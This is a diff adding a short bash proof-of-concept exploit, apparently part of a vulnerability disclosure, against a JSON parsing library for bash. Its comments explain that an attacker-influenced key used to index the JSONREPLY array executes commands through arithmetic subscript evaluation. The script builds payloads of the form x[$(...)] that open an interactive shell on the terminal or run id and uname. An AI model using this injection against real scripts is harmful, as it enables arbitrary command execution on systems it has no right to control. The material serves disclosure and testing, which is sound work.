@@ -1,0 +1,19 @@
+#!/usr/bin/env bash
+# BUG-03 - a consumer that indexes JSONREPLY with an attacker influenced key runs
+# commands. The attacker also picks the result TYPE (BUG-06), so JSONREPLY is an
+# indexed array or scalar, its subscript is arithmetic, and arithmetic runs $(...).
+# No shadowing, no old BASH_COMPAT. This is a plain, current bash.
+JP=${JP:-./json-parse.bash}
+. "$JP" || exit 1
+
+if [[ $1 == --interactive && -t 0 ]]; then
+	field='x[$(bash -i <>/dev/tty >&0 2>&0)]'
+else
+	field='x[$(bash -c "echo; echo [+] RCE from a normal JSONREPLY read; id; uname -sm" >&2)]'
+fi
+
+# consumer expects an object and looks up a user named field
+lookup() { json-parse <<< "$1"; printf 'value: %s\n' "${JSONREPLY[$2]}"; }
+
+# attacker sends an array instead of the object the consumer expected
+lookup '["data"]' "$field"
